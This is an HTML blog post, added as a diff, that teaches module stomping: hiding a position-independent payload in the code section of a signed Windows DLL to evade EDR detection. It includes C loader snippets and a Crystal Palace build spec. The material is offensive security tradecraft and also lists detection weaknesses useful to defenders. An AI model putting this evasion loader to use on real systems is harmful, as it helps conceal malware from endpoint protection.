@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en" class="no-js">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#05080a">
+<title>Module Stomping with PIC — Wiktor Zaremba</title>
+<meta name="description" content="How module stomping works: loading a PICO payload over the .text section of a legitimate signed DLL, and fixing up .pdata unwind information.">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header>
+  <nav>
+    <a class="brand" href="../">WZ<b>//</b>SECURITY</a>
+    <div class="navlinks">
+      <a href="../">Home</a>
+      <a href="../cv.html">CV</a>
+      <a href="../portfolio.html">Portfolio</a>
+      <a href="../blog.html" aria-current="page">Blog</a>
+    </div>
+  </nav>
+</header>
+
+<main>
+  <article class="post">
+    <header class="post-head">
+      <time datetime="2026-12-14">2026-12-14</time>
+      <h1>Module Stomping with PIC</h1>
+      <div class="tags">
+        <span class="tag">Module Stomping</span>
+        <span class="tag">PIC</span>
+        <span class="tag">Crystal Palace</span>
+        <span class="tag">Windows Internals</span>
+        <span class="tag">EDR Evasion</span>
+      </div>
+    </header>
+
+    <div class="post-body">
+      <p>Module stomping is a technique for hiding executable code inside a legitimate, signed DLL. Instead of allocating new memory with <code>VirtualAlloc</code> and marking it <code>PAGE_EXECUTE_READWRITE</code> — which is a classic red flag for EDRs — the loader maps a normal system DLL, overwrites its <code>.text</code> section with the payload, and executes from there. The memory now belongs to a module that looks legitimate in the process's module list.</p>
+
+      <p>This article walks through a Crystal Palace implementation of module stomping. It loads a position-independent code (PIC) blob over the <code>.text</code> section of <code>xpsservices.dll</code>, fixes up the unwind information in <code>.pdata</code>, and transfers execution to the payload without leaving the loader in the call stack.</p>
+
+      <h2>Why module stomping</h2>
+      <p>Classic payload staging allocates private memory, writes the shellcode, flips the page to executable, and calls it. EDRs watch for this pattern: <code>VirtualAlloc</code> with <code>PAGE_EXECUTE_READWRITE</code>, followed by <code>CreateThread</code> or <code>CreateRemoteThread</code>, followed by execution from private memory. Even if the payload itself is clean, the allocation pattern is suspicious.</p>
+
+      <p>Module stomping avoids that pattern. The memory is already mapped as part of a legitimate DLL. The permissions are changed only temporarily while writing, then restored to <code>PAGE_EXECUTE_READ</code>. From the EDR's point of view, the thread is executing code inside a signed system module. The instruction pointer and the module list both look normal.</p>
+
+      <p>The trade-off is that overwriting a module's <code>.text</code> section corrupts it. If anything else in the process tries to use the original functions in that section, it will crash or behave unpredictably. The loader therefore picks a DLL that is loaded but not actively used, and it only needs the stomped section to be large enough for the payload.</p>
+
+      <h2>Loading the target DLL</h2>
+      <p>The first step is to map the DLL into the process without resolving its imports. <code>LoadLibraryExW</code> with <code>DONT_RESOLVE_DLL_REFERENCES</code> does exactly that: the module is loaded and its sections are mapped, but its dependencies are not resolved and its entry point is not called. That gives us a module with valid PE headers and section table, without the side effects of a full load.</p>
+
+<pre><code>HMODULE hModule = KERNEL32$LoadLibraryExW(
+    L"c:\\windows\\system32\\xpsservices.dll",
+    NULL,
+    DONT_RESOLVE_DLL_REFERENCES
+);
+
+ParseDLL((char *)hModule, &amp;parser);</code></pre>
+
+      <p>The <code>ParseDLL</code> helper builds a <code>DLLDATA</code> structure with pointers to the DOS header, NT headers, optional header, and section table. From there we can inspect the sections and their characteristics.</p>
+
+      <h2>Finding a suitable section</h2>
+      <p>We need two sections: one executable section to hold the code and one writable section to hold the data. The loader walks the section table and picks the first section that matches the required flags and is large enough for the payload.</p>
+
+<pre><code>char * findSection(DLLDATA * data, int flags, int minSize, DWORD * size) {
+    DWORD numberOfSections = data-&gt;NtHeaders-&gt;FileHeader.NumberOfSections;
+    IMAGE_SECTION_HEADER * sectionHdr =
+        (IMAGE_SECTION_HEADER *)PTR_OFFSET(data-&gt;OptionalHeader,
+            data-&gt;NtHeaders-&gt;FileHeader.SizeOfOptionalHeader);
+
+    for (int x = 0; (x + 1) &lt; numberOfSections; x++) {
+        if (FLAG(sectionHdr-&gt;Characteristics, flags) &amp;&amp;
+            sectionHdr-&gt;SizeOfRawData &gt;= minSize) {
+            if (size != NULL)
+                *size = sectionHdr-&gt;SizeOfRawData;
+            return (char *)data-&gt;DosHeader + sectionHdr-&gt;VirtualAddress;
+        }
+        sectionHdr++;
+    }
+    return NULL;
+}</code></pre>
+
+      <p>For the code section we look for <code>IMAGE_SCN_MEM_READ | IMAGE_SCN_MEM_EXECUTE</code>; for the data section, <code>IMAGE_SCN_MEM_READ | IMAGE_SCN_MEM_WRITE</code>. The size check uses <code>PicoCodeSize</code> and <code>PicoDataSize</code> to make sure the payload fits.</p>
+
+      <h2>Writing the PIC payload</h2>
+      <p>Once the sections are found, the loader changes the code section's protection to <code>PAGE_READWRITE</code>, copies the PIC blob into it with <code>PicoLoad</code>, and restores the protection to <code>PAGE_EXECUTE_READ</code>. The data section is handled similarly. The <code>PicoLoad</code> function resolves the payload's internal relocations and applies any fixups required by the Crystal Palace PIC format.</p>
+
+<pre><code>KERNEL32$VirtualProtect(code, szText, PAGE_READWRITE, &amp;oldProt);
+PicoLoad(&amp;funcs, g_pico, code, data);
+KERNEL32$VirtualProtect(code, szText, PAGE_EXECUTE_READ, &amp;oldProt);</code></pre>
+
+      <h2>Fixing unwind information</h2>
+      <p>On x64, the unwinder needs valid <code>RUNTIME_FUNCTION</code> entries in the <code>.pdata</code> section to walk the stack. If the payload's code is executed from a module whose <code>.pdata</code> does not describe it, stack walks will fail or produce invalid frames. That is a problem for both debugging and EDR inspection.</p>
+
+      <p>The loader handles this by relocating the payload's own unwind data over the target module's <code>.pdata</code>. The PIC format includes an unwind data block; <code>PicoGetUnwindData</code> returns it, and <code>RelocateAndFix</code> adjusts the <code>BeginAddress</code>, <code>EndAddress</code>, and <code>UnwindData</code> fields by the difference between the old and new base addresses.</p>
+
+<pre><code>#ifdef WIN_X64
+void RelocateAndFix(_RESOURCE * src, char * dst, char * oldBase, char * newBase) {
+    DWORD baseDiff = (ULONG_PTR)oldBase - (ULONG_PTR)newBase;
+    PRUNTIME_FUNCTION rt_dst = (PRUNTIME_FUNCTION)dst;
+    PRUNTIME_FUNCTION rt_src = (PRUNTIME_FUNCTION)src-&gt;value;
+    DWORD count = src-&gt;length / sizeof(RUNTIME_FUNCTION);
+
+    for (int x = 0; x &lt; count; x++) {
+        rt_dst-&gt;BeginAddress = rt_src-&gt;BeginAddress + baseDiff;
+        rt_dst-&gt;EndAddress   = rt_src-&gt;EndAddress + baseDiff;
+        rt_dst-&gt;UnwindData   = rt_src-&gt;UnwindData + baseDiff;
+        rt_dst++;
+        rt_src++;
+    }
+}
+#endif</code></pre>
+
+      <p>The relocation assumes the payload's <code>RUNTIME_FUNCTION</code> entries are sorted consistently with the existing entries in the target <code>.pdata</code>. That is not guaranteed in general, but it works when the payload is small and the entries happen to land in a compatible range.</p>
+
+      <h2>Executing the payload</h2>
+      <p>On x64, the loader transfers control with <code>__transfer</code>, which tears down the loader's stack frame and jumps to the payload entry point. That keeps <code>go()</code> out of the call stack — an important detail, because a stack walker should not see the loader as the caller of the payload.</p>
+
+<pre><code>#ifdef WIN_X64
+    __transfer((TRANSFERFUNC)PicoEntryPoint(g_pico, code));
+#else
+    KERNEL32$WaitForSingleObject(
+        KERNEL32$CreateThread(NULL, 0,
+            (LPTHREAD_START_ROUTINE)PicoEntryPoint(g_pico, code),
+            NULL, 0, NULL),
+        -1
+    );
+#endif</code></pre>
+
+      <p>On x86, there is no equivalent <code>__transfer</code>, so the loader creates a new thread and waits for it to complete. The trade-off is that the loader stays in the call stack of the new thread, which is less clean from an OPSEC perspective.</p>
+
+      <h2>The Crystal Palace spec</h2>
+      <p>The build is driven by a Crystal Palace <code>.spec</code> file. It loads the object file, turns it into PIC with <code>+gofirst</code> (placing <code>go()</code> at offset 0) and <code>+optimize</code>, includes the PIC services and the Tradecraft Garden library, and links the payload as <code>my_data</code>.</p>
+
+<pre><code>name        "Module Stomping"
+describe    "Load a PICO over a stomped module"
+
+x64:
+    load "bin/loader.x64.o"
+        make pic +gofirst +optimize
+        run "../simple_pic/services.spec"
+        mergelib "../libtcg/libtcg.x64.zip"
+        push $OBJECT
+            make object +optimize +unwind
+            export
+            link "my_data"
+        export</code></pre>
+
+      <p>The <code>+unwind</code> flag is what embeds the unwind data in the payload. Without it, the loader would have nothing to relocate over <code>.pdata</code>.</p>
+
+      <h2>Limitations and OPSEC notes</h2>
+      <ul>
+        <li><strong>Module corruption.</strong> The stomped DLL's <code>.text</code> section is overwritten. If anything else in the process uses that section, it will crash. Choose a DLL that is loaded but not actively used.</li>
+        <li><strong>Size constraints.</strong> The payload must fit into the chosen section. Large payloads may not fit in a small DLL section.</li>
+        <li><strong>Unwind data ordering.</strong> The <code>RUNTIME_FUNCTION</code> entries must be sorted consistently with the target module's <code>.pdata</code>. This is not guaranteed and can break stack walks.</li>
+        <li><strong>Module list anomalies.</strong> A sophisticated EDR can compare the on-disk DLL with the in-memory copy and detect that <code>.text</code> has been modified. Code integrity checks (for example, <code>LdrVerifyImageMatchesChecksum</code>) can catch this.</li>
+        <li><strong>x64 vs x86.</strong> The <code>__transfer</code> trick is x64-specific. On x86, the loader uses a new thread and stays in the call stack.</li>
+        <li><strong>PIC packaging.</strong> The payload must be position-independent and must not rely on runtime imports. The Crystal Palace build handles this, but it imposes constraints on the payload code.</li>
+      </ul>
+
+      <h2>Why it matters</h2>
+      <p>Module stomping is one of the classic techniques for hiding executable code inside a legitimate module. It avoids the <code>VirtualAlloc(PAGE_EXECUTE_READWRITE)</code> pattern that EDRs watch for, and it makes the payload's instruction pointer point into a signed system DLL. Combined with PIC packaging and unwind data relocation, it produces a loader that is harder to detect than a naive <code>VirtualAlloc</code> + <code>CreateThread</code> chain.</p>
+
+      <p>The code in this article is based on the Tradecraft Garden module stomping example. The full implementation, including the Crystal Palace spec and the PIC services, is available in the repository linked below.</p>
+    </div>
+
+    <footer class="post-foot">
+      <a href="../blog.html">← Back to blog</a>
+    </footer>
+  </article>
+</main>
+
+<footer><div>© <span id="yr"></span> Wiktor Zaremba — red team · malware dev · AI security</div></footer>
+<script src="../assets/main.js" defer></script>
+</body>
+</html>
